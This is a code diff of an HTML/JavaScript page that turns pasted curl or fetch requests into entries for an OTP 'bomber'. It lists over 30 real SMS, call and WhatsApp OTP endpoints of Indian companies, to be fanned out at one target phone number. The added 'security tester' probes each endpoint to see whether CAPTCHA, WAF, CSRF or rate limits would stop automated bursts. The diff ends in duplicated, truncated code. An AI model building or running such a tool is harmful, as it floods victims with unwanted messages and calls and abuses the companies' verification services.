@@ -3,22 +3,40 @@
 <head>
 <meta charset="UTF-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-<title>curl → a(...) + Endpoints</title>
+<title>curl / fetch → a(...) + Tester</title>
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
   body { font-family: system-ui, sans-serif; background: #0f1115; color: #e6e6e6; padding: 2rem 1rem; }
-  .wrap { max-width: 1000px; margin: 0 auto; }
+  .wrap { max-width: 1050px; margin: 0 auto; }
   h1 { font-size: 1.6rem; margin-bottom: 0.4rem; }
   .sub { color: #888; font-size: 0.9rem; margin-bottom: 1.2rem; }
-  h2 { font-size: 1.1rem; margin: 1.5rem 0 0.6rem; }
-  textarea { width: 100%; min-height: 140px; padding: 0.9rem; background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; color: #e6e6e6; font-family: ui-monospace, monospace; font-size: 0.85rem; outline: none; resize: vertical; }
+  h2 { font-size: 1.1rem; margin: 1.6rem 0 0.6rem; }
+  textarea { width: 100%; min-height: 150px; padding: 0.9rem; background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; color: #e6e6e6; font-family: ui-monospace, monospace; font-size: 0.82rem; outline: none; resize: vertical; }
   textarea:focus { border-color: #4a7dff; }
-  button { margin-top: 0.75rem; padding: 0.8rem 1.2rem; background: #4a7dff; border: none; border-radius: 8px; color: white; font-weight: 600; cursor: pointer; }
-  button:hover { background: #3a6ae8; }
-  .out { margin-top: 1rem; background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; padding: 0.9rem; font-family: ui-monospace, monospace; font-size: 0.8rem; white-space: pre-wrap; word-break: break-all; color: #a5d6ff; min-height: 60px; }
+  button { margin-top: 0.65rem; padding: 0.75rem 1.15rem; background: #4a7dff; border: none; border-radius: 8px; color: white; font-weight: 600; cursor: pointer; font-size: 0.9rem; }
+  button:hover:not(:disabled) { background: #3a6ae8; }
+  button:disabled { opacity: 0.5; cursor: not-allowed; }
+  .secondary { background: #2a2e38; margin-left: 0.5rem; }
+  .secondary:hover:not(:disabled) { background: #353a46; }
+  .testbtn { background: #16a34a; margin-left: 0.5rem; }
+  .testbtn:hover:not(:disabled) { background: #15803d; }
+  .out { margin-top: 1rem; background: #1a1d24; border: 1px solid #2a2e38; border-radius: 8px; padding: 0.9rem; font-family: ui-monospace, monospace; font-size: 0.8rem; white-space: pre-wrap; word-break: break-all; color: #a5d6ff; min-height: 55px; }
   .err { color: #f87171; margin-top: 0.6rem; font-size: 0.85rem; }
-  .copy { background: #2a2e38; margin-left: 0.5rem; }
-  .copy:hover { background: #353a46; }
+  .row-actions { display: flex; flex-wrap: wrap; align-items: center; }
+  .test-box { margin-top: 1rem; background: #141820; border: 1px solid #2a2e38; border-radius: 10px; padding: 1rem; }
+  .verdict { font-size: 1rem; font-weight: 700; padding: 0.65rem 0.9rem; border-radius: 8px; margin-bottom: 0.8rem; }
+  .verdict.open { background: rgba(74,222,128,0.14); color: #4ade80; border: 1px solid rgba(74,222,128,0.3); }
+  .verdict.moderate { background: rgba(251,191,36,0.14); color: #fbbf24; border: 1px solid rgba(251,191,36,0.3); }
+  .verdict.tight { background: rgba(248,113,113,0.14); color: #f87171; border: 1px solid rgba(248,113,113,0.3); }
+  .kv { display: grid; grid-template-columns: 160px 1fr; gap: 0.35rem 0.8rem; font-size: 0.82rem; margin-bottom: 0.8rem; }
+  .kv .k { color: #888; }
+  .kv .v { font-family: ui-monospace, monospace; color: #ccc; word-break: break-all; }
+  .checks { list-style: none; font-size: 0.82rem; display: flex; flex-direction: column; gap: 0.3rem; }
+  .checks li { padding: 0.35rem 0.6rem; border-radius: 6px; background: #1a1d24; border: 1px solid #2a2e38; }
+  .checks li.pass { color: #4ade80; }
+  .checks li.fail { color: #f87171; }
+  .checks li.warn { color: #fbbf24; }
+  .resp-preview { margin-top: 0.75rem; max-height: 180px; overflow: auto; background: #0f1115; border: 1px solid #2a2e38; border-radius: 6px; padding: 0.7rem; font-family: ui-monospace, monospace; font-size: 0.78rem; color: #a5d6ff; white-space: pre-wrap; word-break: break-all; }
   table { width: 100%; border-collapse: collapse; font-size: 0.82rem; margin-top: 0.5rem; }
   th, td { text-align: left; padding: 0.55rem 0.7rem; border-bottom: 1px solid #2a2e38; }
   th { color: #888; font-weight: 600; text-transform: uppercase; font-size: 0.7rem; letter-spacing: 0.5px; }
@@ -27,24 +45,27 @@
   .type.SMS { background: rgba(74,222,128,0.15); color: #4ade80; }
   .type.Call { background: rgba(251,191,36,0.15); color: #fbbf24; }
   .type.WhatsApp { background: rgba(74,222,128,0.15); color: #4ade80; }
-  .row-actions { display: flex; gap: 0.5rem; flex-wrap: wrap; }
 </style>
 </head>
 <body>
 <div class="wrap">
-  <h1>curl → a(...) + Endpoints</h1>
-  <p class="sub">Paste a curl command. Get a compact test-num.js entry.</p>
+  <h1>curl / fetch → <code>a(...)</code> + Security Tester</h1>
+  <p class="sub">Paste <b>Copy as cURL</b> or <b>Copy as fetch</b>. Test whether endpoint is open, moderate, or tightly protected.</p>
 
-  <h2>curl → <code>a(...)</code> entry</h2>
-  <textarea id="in" placeholder='curl "https://example.com/api" -X POST -H "Content-Type: application/json" -d '{"mobile":"9999999999"}'></textarea>
+  <h2>1. Paste cURL or fetch(...)</h2>
+  <textarea id="in" placeholder='Paste cURL or fetch("https://...", {...}) here'></textarea>
+
   <div class="row-actions">
-    <button id="go">Convert</button>
-    <button id="copy" class="copy">Copy output</button>
+    <button id="go">Convert → a(...)</button>
+    <button id="test" class="testbtn">Test Fetch (Live)</button>
+    <button id="copy" class="secondary">Copy a(...) output</button>
   </div>
+
   <div id="err" class="err"></div>
   <div id="out" class="out"></div>
+  <div id="testResult"></div>
 
-  <h2>Fan-out endpoints (32)</h2>
+  <h2>2. Fan-out endpoints (32)</h2>
   <p class="sub">Hit <code style="background:#1a1d24;padding:0.15rem 0.4rem;border-radius:4px;color:#a5d6ff;">/api/test-num?num=&lt;number&gt;</code> to fire all of them.</p>
   <div id="tableWrap"></div>
 </div>
@@ -60,8 +81,7 @@ const KEEP = new Set([
   "device_id", "deviceid", "session_id", "sessionid",
   "app_version", "appversion", "platform", "source", "tenant",
   "next-action", "next-router-state-tree", "x-deployment-id",
-  "baggage", "sentry-trace",
-  "host", "accept", "accept-language"
+  "baggage", "sentry-trace", "accept", "accept-language"
 ]);
 
 function cleanCookie(raw) {
@@ -78,115 +98,354 @@ $("copy").addEventListener("click", () => {
   const t = $("out").textContent;
   if (t) navigator.clipboard.writeText(t);
 });
+$("test").addEventListener("click", runSecurityTest);
+
+function getParsedConfig() {
+  const raw = $("in").value.trim();
+  if (!raw) throw new Error("Paste a cURL or fetch command first.");
+  let cfg;
+  if (/^curl\b/i.test(raw)) {
+    cfg = parseCurl(raw);
+  } else if (/fetch\s*\(/i.test(raw)) {
+    cfg = parseFetch(raw);
+  } else {
+    throw new Error("Input must start with curl or contain fetch(...)");
+  }
+
+  const phoneRegex = /\b(?:\+?91)?[6-9]\d{9}\b/g;
+  const finalHeaders = {};
+  for (const [k, v] of Object.entries(cfg.headers || {})) {
+    const lk = k.toLowerCase();
+    if (!KEEP.has(lk)) continue;
+    finalHeaders[lk] = lk === "cookie" ? cleanCookie(v) : v;
+  }
+
+  let bodyOut = cfg.body;
+  if (cfg.body !== undefined && cfg.body !== null) {
+    const bodyWithN = String(cfg.body).replace(phoneRegex, "${n}");
+    try {
+      const parsed = JSON.parse(bodyWithN);
+      bodyOut = "J(" + JSON.stringify(parsed) + ")";
+    } catch {
+      bodyOut = "`" + bodyWithN.replace(/`/g, "\\`") + "`";
+    }
+  }
+
+  const cleanUrl = cfg.url.replace(phoneRegex, "${n}");
+
+  let name = "API";
+  try {
+    const host = new URL(cleanUrl.replace(/\$\{n\}/g, "9999999999")).hostname.replace(/^www\./, "");
+    name = host.split(".")[0];
+    name = name.charAt(0).toUpperCase() + name.slice(1);
+  } catch {}
+
+  let type = "SMS";
+  if (cfg.body && /voice|call/i.test(cfg.body)) type = "Call";
+  if (cfg.body && /whatsapp/i.test(cfg.body)) type = "WhatsApp";
+
+  return { cfg, finalHeaders, bodyOut, cleanUrl, name, type, raw };
+}
 
 function convert() {
   $("err").textContent = "";
   $("out").textContent = "";
-  const raw = $("in").value.trim();
-  if (!raw) { $("err").textContent = "Paste a curl command first."; return; }
-
   try {
-    const cmd = tokenize(raw);
-    if (!cmd.length || cmd[0] !== "curl") { $("err").textContent = "Command must start with curl."; return; }
-
-    let url = "";
-    let method = "GET";
-    const headers = {};
-    let body = undefined;
-
-    for (let i = 1; i < cmd.length; i++) {
-      const t = cmd[i];
-      const next = () => cmd[++i];
-
-      if (t === "-X" || t === "--request") { method = next(); }
-      else if (t === "-H" || t === "--header") {
-        const h = next();
-        const idx = h.indexOf(":");
-        if (idx > 0) {
-          const k = h.slice(0, idx).trim();
-          let v = h.slice(idx + 1).trim();
-          if (KEEP.has(k.toLowerCase())) {
-            if (k.toLowerCase() === "cookie") v = cleanCookie(v);
-            if (v) headers[k.toLowerCase()] = v;
-          }
-        }
-      }
-      else if (t === "-d" || t === "--data" || t === "--data-raw" || t === "--data-binary") { body = next(); if (method === "GET") method = "POST"; }
-      else if (t === "--url") { url = next(); }
-      else if (t === "-A" || t === "--user-agent") { headers["user-agent"] = next(); }
-      else if (t === "-b" || t === "--cookie") { headers["cookie"] = cleanCookie(next()); }
-      else if (t === "-e" || t === "--referer") { headers["referer"] = next(); }
-      else if (t.startsWith("-")) { /* skip unknown flag */ }
-      else if (!url) { url = t; }
-    }
-
-    if (!url) { $("err").textContent = "No URL found."; return; }
-
-    // --- Detect phone number in body or URL and replace with ${n} ---
-    const phoneRegex = /\b(?:\+?91)?[6-9]\d{9}\b/g;
-
-    // Replace phone in body
-    let bodyOut = body;
-    if (body !== undefined) {
-      // First replace phone numbers in the raw body string
-      const bodyWithN = body.replace(phoneRegex, "${n}");
-      try {
-        const parsed = JSON.parse(bodyWithN);
-        bodyOut = "J(" + JSON.stringify(parsed) + ")";
-      } catch {
-        bodyOut = "`" + bodyWithN.replace(/`/g, "\\`") + "`";
-      }
-    }
-
-    // Replace phone in URL
-    url = url.replace(phoneRegex, "${n}");
-
-    // Derive name from hostname
-    let name = "API";
-    try { name = new URL(url.replace(/\$\{n\}/g, "9999999999")).hostname.replace(/^www\./, "").split(".")[0]; name = name.charAt(0).toUpperCase() + name.slice(1); } catch {}
-
-    // Heuristic for type
-    let type = "SMS";
-    if (body && /voice|call/i.test(body)) type = "Call";
-    if (body && /whatsapp|wa/i.test(body)) type = "WhatsApp";
-
-    const hStr = Object.keys(headers).length ? JSON.stringify(headers) : "{}";
-    const parts = [`"${name}"`, `"${type}"`, `"${url}"`, `"${method}"`, hStr];
+    const { finalHeaders, bodyOut, cleanUrl, name, type, cfg } = getParsedConfig();
+    const hStr = Object.keys(finalHeaders).length ? JSON.stringify(finalHeaders) : "{}";
+    const parts = [`"${name}"`, `"${type}"`, `"${cleanUrl}"`, `"${cfg.method}"`, hStr];
     if (bodyOut !== undefined) parts.push(bodyOut);
-
     $("out").textContent = `a(${parts.join(",")})`;
   } catch (e) {
     $("err").textContent = "Parse error: " + e.message;
   }
 }
 
-function tokenize(s) {
-  const out = [];
-  let cur = "";
-  let quote = null;
-  let i = 0;
+// ================= SECURITY TESTER =================
+async function runSecurityTest() {
+  $("err").textContent = "";
+  $("testResult").innerHTML = "";
 
+  let parsed;
+  try {
+    parsed = getParsedConfig();
+  } catch (e) {
+    $("err").textContent = e.message;
+    return;
+  }
+
+  const { cfg, raw } = parsed;
+  const btn = $("test");
+  btn.disabled = true;
+  btn.textContent = "Testing…";
+
+  const checks = [];
+  const t0 = performance.now();
+  let status = 0, statusText = "", respText = "", respHeaders = {}, corsBlocked = false, networkError = null;
+
+  // Build live request with full pasted headers (except forbidden ones browser drops)
+  const liveHeaders = {};
+  for (const [k, v] of Object.entries(cfg.headers || {})) {
+    const lk = k.toLowerCase();
+    // Browser forbids setting these in fetch
+    if (["cookie","user-agent","origin","referer","host","content-length","sec-ch-ua","sec-ch-ua-mobile","sec-ch-ua-platform","sec-fetch-dest","sec-fetch-mode","sec-fetch-site"].includes(lk)) continue;
+    liveHeaders[k] = v;
+  }
+
+  const opts = {
+    method: cfg.method || "GET",
+    headers: liveHeaders,
+    body: cfg.method !== "GET" && cfg.method !== "HEAD" && cfg.body !== undefined ? cfg.body : undefined,
+    mode: "cors",
+    credentials: "omit",
+    redirect: "follow",
+  };
+
+  try {
+    const res = await fetch(cfg.url, opts);
+    status = res.status;
+    statusText = res.statusText;
+    res.headers.forEach((v, k) => { respHeaders[k.toLowerCase()] = v; });
+    respText = await res.text();
+  } catch (e) {
+    corsBlocked = /Failed to fetch|CORS|NetworkError/i.test(String(e)) || e.name === "TypeError";
+    networkError = e.message || String(e);
+  }
+
+  const ms = Math.round(performance.now() - t0);
+
+  // --- Analyze ---
+  const h = respHeaders;
+  const lowerResp = respText.toLowerCase();
+
+  // 1. CORS
+  if (corsBlocked) {
+    checks.push({ level: "warn", text: `Cross-origin fetch blocked (${networkError}). Likely no Access-Control-Allow-Origin: *. Server-side (test-num.js) will still work.` });
+  } else {
+    checks.push({ level: "pass", text: "CORS allowed from browser context." });
+  }
+
+  // 2. Status
+  if (status >= 200 && status < 300) {
+    checks.push({ level: "pass", text: `HTTP ${status} ${statusText} in ${ms}ms — accepted.` });
+  } else if (status === 401 || status === 403) {
+    checks.push({ level: "fail", text: `HTTP ${status} ${statusText} — blocked (auth/CSRF/WAF).` });
+  } else if (status === 404) {
+    checks.push({ level: "fail", text: `HTTP 404 — endpoint missing or wrong path.` });
+  } else if (status === 429) {
+    checks.push({ level: "warn", text: `HTTP 429 — rate limited.` });
+  } else if (status >= 500) {
+    checks.push({ level: "warn", text: `HTTP ${status} — server error (may still be valid request).` });
+  } else if (status > 0) {
+    checks.push({ level: "warn", text: `HTTP ${status} ${statusText}.` });
+  }
+
+  // 3. WAF / protection headers
+  const wafSignals = ["cf-ray","cf-cache-status","x-sucuri-id","x-sucuri-block","server"];
+  const serverHeader = (h["server"] || "").toLowerCase();
+  if (serverHeader.includes("cloudflare") || h["cf-ray"]) {
+    checks.push({ level: "warn", text: `Cloudflare detected (cf-ray: ${h["cf-ray"] || "present"}). May challenge/block automated bursts.` });
+  }
+  if (/cloudflare|attention required|captcha|challenge/i.test(respText.slice(0, 2000))) {
+    checks.push({ level: "fail", text: "Response body looks like a Cloudflare/WAF challenge page." });
+  }
+  if (h["x-sucuri-block"]) checks.push({ level: "fail", text: "Sucuri WAF block header present." });
+
+  // 4. CSRF / token signals
+  if (/csrf|xsrf|invalid token|token expired/i.test(respText)) {
+    checks.push({ level: "warn", text: "Body mentions CSRF/XSRF/token — may need valid session token." });
+  }
+  if (h["set-cookie"]) {
+    checks.push({ level: "pass", text: "Set-Cookie present — server tracked session." });
+  }
+
+  // 5. Response body signals
+  if (/otp|sent|success|true/i.test(respText) && status >= 200 && status < 300) {
+    checks.push({ level: "pass", text: "Response looks like OTP/success confirmation." });
+  }
+  if (/rate limit|too many|try again/i.test(respText)) {
+    checks.push({ level: "warn", text: "Body mentions rate-limit / try-again." });
+  }
+  if (/invalid|error|failed|unauthorized|forbidden/i.test(respText) && status < 300) {
+    checks.push({ level: "warn", text: "HTTP 2xx but body says invalid/error — request may be rejected softly." });
+  }
+
+  // 6. Missing auth check
+  if (!cfg.headers?.["authorization"] && !(cfg.headers?.["cookie"] || "").match(/token|session|auth/i)) {
+    checks.push({ level: "pass", text: "No auth/token header required in pasted request — open-style endpoint." });
+  } else {
+    checks.push({ level: "warn", text: "Request carries auth/cookie token — may expire or be bound to device." });
+  }
+
+  // 7. Phone number present?
+  if (parsed.cleanUrl.includes("${n}") || (parsed.bodyOut || "").includes("${n}")) {
+    checks.push({ level: "pass", text: "Phone number replaced with ${n} — number is dynamic." });
+  } else {
+    checks.push({ level: "warn", text: "No 10-digit phone number detected in URL/body — double-check." });
+  }
+
+  // 8. Verdict
+  const failCount = checks.filter(c => c.level === "fail").length;
+  const warnCount = checks.filter(c => c.level === "warn").length;
+
+  let verdictClass = "open", verdictText = "";
+  if (failCount > 0 || status === 401 || status === 403 || status === 404) {
+    verdictClass = "tight";
+    verdictText = "🔒 TIGHT SECURITY / BLOCKED — needs valid token/session or headers, or WAF blocks server-side.";
+  } else if (corsBlocked || warnCount >= 2 || status === 429) {
+    verdictClass = "moderate";
+    verdictText = "⚠️ MODERATE — works server-side, but may need specific headers/cookies. Rate limits possible.";
+  } else if (status >= 200 && status < 300) {
+    verdictClass = "open";
+    verdictText = "✅ OPEN — accepted. Safe to add to test-num.js with minimal headers.";
+  } else {
+    verdictClass = "moderate";
+    verdictText = "⚠️ UNCERTAIN — check status and body preview below.";
+  }
+
+  renderTestResult({ verdictClass, verdictText, status, statusText, ms, checks, respText, respHeaders });
+  btn.disabled = false;
+  btn.textContent = "Test Fetch (Live)";
+}
+
+function renderTestResult({ verdictClass, verdictText, status, statusText, ms, checks, respText, respHeaders }) {
+  const items = checks.map(c => `<li class="${c.level}">${escapeHtml(c.text)}</li>`).join("");
+  const bodyPreview = respText ? escapeHtml(respText.slice(0, 1500)) + (respText.length > 1500 ? "\n… (truncated)" : "") : "(empty response)";
+
+  $("testResult").innerHTML = `
+    <div class="test-box">
+      <div class="verdict ${verdictClass}">${verdictText}</div>
+      <div class="kv">
+        <div class="k">Status</div><div class="v">${status || "—"} ${escapeHtml(statusText)}</div>
+        <div class="k">Duration</div><div class="v">${ms}ms</div>
+        <div class="k">Server</div><div class="v">${escapeHtml(respHeaders["server"] || "—")}</div>
+        <div class="k">Content-Type</div><div class="v">${escapeHtml(respHeaders["content-type"] || "—")}</div>
+      </div>
+      <ul class="checks">${items}</ul>
+      <div class="resp-preview">${bodyPreview}</div>
+    </div>
+  `;
+}
+
+// ================= PARSERS =================
+function parseCurl(raw) {
+  const cmd = tokenize(raw);
+  if (!cmd.length || cmd[0] !== "curl") throw new Error("Not curl");
+  let url = "", method = "GET", body;
+  const headers = {};
+
+  for (let i = 1; i < cmd.length; i++) {
+    const t = cmd[i];
+    const next = () => cmd[++i];
+
+    if (t === "-X" || t === "--request") method = next();
+    else if (t === "-H" || t === "--header") {
+      const h = next(); const idx = h.indexOf(":");
+      if (idx > 0) headers[h.slice(0, idx).trim()] = h.slice(idx + 1).trim();
+    }
+    else if (t === "-d" || t === "--data" || t === "--data-raw" || t === "--data-binary") { body = next(); if (method === "GET") method = "POST"; }
+    else if (t === "--url") url = next();
+    else if (t === "-A" || t === "--user-agent") headers["user-agent"] = next();
+    else if (t === "-b" || t === "--cookie") headers["cookie"] = next();
+    else if (t === "-e" || t === "--referer") headers["referer"] = next();
+    else if (t.startsWith("-")) { /* skip */ }
+    else if (!url) url = t;
+  }
+  if (!url) throw new Error("No URL in curl");
+  return { url, method, headers, body };
+}
+
+function tokenize(s) {
+  const out = []; let cur = ""; let quote = null; let i = 0;
   while (i < s.length) {
     const c = s[i];
-
     if (quote) {
       if (c === "\\" && quote === '"' && i + 1 < s.length) { cur += s[i + 1]; i += 2; continue; }
       if (c === quote) { quote = null; i++; continue; }
       cur += c; i++; continue;
     }
-
     if (c === "'" || c === '"') { quote = c; i++; continue; }
     if (c === "\\" && i + 1 < s.length) {
       if (s[i + 1] === "\n") { i += 2; continue; }
       cur += s[i + 1]; i += 2; continue;
     }
-    if (/\s/.test(c)) {
-      if (cur) { out.push(cur); cur = ""; }
-      i++; continue;
-    }
+    if (/\s/.test(c)) { if (cur) { out.push(cur); cur = ""; } i++; continue; }
     cur += c; i++;
   }
   if (cur) out.push(cur);
+  return out;
+}
+
+function parseFetch(raw) {
+  const start = raw.indexOf("fetch");
+  if (start === -1) throw new Error("No fetch found");
+
+  let i = raw.indexOf("(", start);
+  if (i === -1) throw new Error("No ( after fetch");
+  i++;
+
+  let depth = 1, quote = null, end = -1;
+  for (; i < raw.length; i++) {
+    const c = raw[i];
+    if (quote) {
+      if (c === "\\") { i++; continue; }
+      if (c === quote) quote = null;
+      continue;
+    }
+    if (c === "'" || c === '"' || c === "`") { quote = c; continue; }
+    if (c === "(") depth++;
+    else if (c === ")") { depth--; if (depth === 0) { end = i; break; } }
+  }
+  if (end === -1) throw new Error("Unbalanced fetch(...)");
+
+  const inner = raw.slice(raw.indexOf("(", start) + 1, end).trim();
+  const args = splitTopLevel(inner);
+  if (args.length === 0) throw new Error("No args");
+
+  const url = evalString(args[0].trim());
+
+  let opts = {};
+  if (args[1]) {
+    const objSrc = args[1].trim();
+    opts = new Function("return (" + objSrc + ")")();
+  }
+
+  const method = (opts.method || "GET").toUpperCase();
+  const headers = opts.headers || {};
+  let body = opts.body;
+  if (typeof body === "string") {
+    try { body = JSON.stringify(JSON.parse(body)); } catch {}
+  } else if (body && typeof body === "object") {
+    body = JSON.stringify(body);
+  }
+
+  return { url, method, headers, body };
+}
+
+function evalString(s) {
+  if ((s.startsWith('"') && s.endsWith('"')) || (s.startsWith("'") && s.endsWith("'")) || (s.startsWith("`") && s.endsWith("`"))) {
+    return new Function("return " + s)();
+  }
+  throw new Error("URL arg not a string literal");
+}
+
+function splitTopLevel(s) {
+  const out = []; let cur = ""; let quote = null; let depth = 0;
+  for (let i = 0; i < s.length; i++) {
+    const c = s[i];
+    if (quote) {
+      cur += c;
+      if (c === "\\" && i + 1 < s.length) { cur += s[++i]; continue; }
+      if (c === quote) quote = null;
+      continue;
+    }
+    if (c === "'" || c === '"' || c === "`") { quote = c; cur += c; continue; }
+    if (c === "{" || c === "[" || c === "(") { depth++; cur += c; continue; }
+    if (c === "}" || c === "]" || c === ")") { depth--; cur += c; continue; }
+    if (c === "," && depth === 0) { out.push(cur); cur = ""; continue; }
+    cur += c;
+  }
+  if (cur.trim()) out.push(cur);
   return out;
 }
 
@@ -199,66 +458,4 @@ const ENDPOINTS = [
   { name: "Zeptp", type: "SMS", url: "https://bff-gateway.zepto.com/api/v1/user/customer/send-otp-sms/", method: "POST" },
   { name: "StudyPanda SMS", type: "SMS", url: "https://studypanda.live/api/nt-auth", method: "POST" },
   { name: "StudyPanda WA", type: "WhatsApp", url: "https://studypanda.live/api/nt-auth", method: "POST" },
-  { name: "StudyPanda SciFun", type: "SMS", url: "https://studypanda.live/api/scienceandfun/login?phone=" + SAMPLE, method: "GET" },
-  { name: "StudyPanda Vibrant", type: "SMS", url: "https://studypanda.live/api/vibrant/login?phone=" + SAMPLE, method: "GET" },
-  { name: "Flipkart Pixel", type: "SMS", url: "https://img1a.flixcart.com/batman-returns/batman-returns/p/images/logo_lite-cbb357.png", method: "GET" },
-  { name: "GoKwik", type: "SMS", url: "https://gkx.gokwik.co/v3/gkstrict/auth/otp/send", method: "POST" },
-  { name: "Hungama", type: "SMS", url: "https://communication.api.hungama.com/v1/communication/otp", method: "POST" },
-  { name: "Smytten", type: "SMS", url: "https://route.smytten.com/discover_user/NewDeviceDetails/addNewOtpCode", method: "POST" },
-  { name: "Animall", type: "SMS", url: "https://animall.in/zap/auth/login", method: "POST" },
-  { name: "InstaCash", type: "SMS", url: "https://getinstacash.in/sell/getData.php", method: "POST" },
-  { name: "FreeFire Bomber", type: "SMS", url: "https://freefire-api.ct.ws/bomber4.php?phone=" + SAMPLE + "&duration=10", method: "GET" },
-  { name: "KPN Fresh", type: "SMS", url: "https://api.kpnfresh.com/s/authn/api/v1/otp-generate?channel=WEB", method: "POST" },
-  { name: "Zomato", type: "SMS", url: "https://www.zomato.com/php/asyncLogin.php", method: "POST" },
-  { name: "Airtel Thanks", type: "SMS", url: "https://www.airtel.in/thanks-app/otp", method: "POST" },
-  { name: "Byjus", type: "SMS", url: "https://byjus.com/api/otp/send", method: "POST" },
-  { name: "Pristyn Care", type: "SMS", url: "https://www.pristyncare.com/api/otp", method: "POST" },
-  { name: "Goibibo SMS", type: "SMS", url: "https://goibibo.com/api/v2/login/sendotp", method: "POST" },
-  { name: "Goibibo SMS 2", type: "SMS", url: "https://goibibo.com/gw/login-register/v1/sendOTP", method: "POST" },
-  { name: "Goibibo Call", type: "Call", url: "https://goibibo.com/api/v1/customers/sendOtp", method: "POST" },
-  { name: "Goibibo SMS 3", type: "SMS", url: "https://goibibo.com/api/v2/otpgenerate", method: "POST" },
-  { name: "Goibibo SMS 4", type: "SMS", url: "https://goibibo.com/v3/auth/otp", method: "POST" },
-  { name: "Makemytrip SMS 2", type: "SMS", url: "https://makemytrip.com/v1/user/otplogin", method: "POST" },
-  { name: "Goibibo SMS 7", type: "SMS", url: "https://goibibo.com/api/v2/auth/send-otp", method: "POST" },
-  { name: "Goibibo WA 2", type: "WhatsApp", url: "https://goibibo.com/v1/user/otplogin", method: "POST" },
-  { name: "Goibibo Call 4", type: "Call", url: "https://goibibo.com/api/v1/customers/sendOtp", method: "POST" },
-  { name: "Goibibo Call 5", type: "Call", url: "https://goibibo.com/api/v2/login/sendotp", method: "POST" },
-  { name: "Makemytrip Call 5", type: "Call", url: "https://makemytrip.com/gw/login-register/v1/sendOTP", method: "POST" },
-  { name: "Goibibo SMS 8", type: "SMS", url: "https://goibibo.com/gw/login-register/v1/sendOTP", method: "POST" },
-  { name: "Makemytrip Call 6", type: "Call", url: "https://makemytrip.com/v3/auth/otp", method: "POST" },
-];
-
-function renderTable() {
-  const rows = ENDPOINTS.map(e => `<tr>
-    <td>${escapeHtml(e.name)}</td>
-    <td><span class="type ${e.type}">${e.type}</span></td>
-    <td>${e.method}</td>
-    <td><code>${escapeHtml(e.url)}</code></td>
-  </tr>`).join("");
-
-  $("tableWrap").innerHTML = `<table>
-    <thead><tr><th>API</th><th>Type</th><th>Method</th><th>URL</th></tr></thead>
-    <tbody>${rows}</tbody>
-  </table>`;
-}
-
-function escapeHtml(s) {
-  return String(s).replace(/[&<>"']/g, c => ({ "&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;" }[c]));
-}
-
-renderTable();
-</script>
-</body>
-</html>>Type</th><th>Method</th><th>URL</th></tr></thead>
-    <tbody>${rows}</tbody>
-  </table>`;
-}
-
-function escapeHtml(s) {
-  return String(s).replace(/[&<>"']/g, c => ({ "&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#39;" }[c]));
-}
-
-renderTable();
-</script>
-</body>
-</html>
+  { name: "StudyPanda SciFun", type: "SMS", url: "https://studypanda.live/api/scienceandfun/login?p
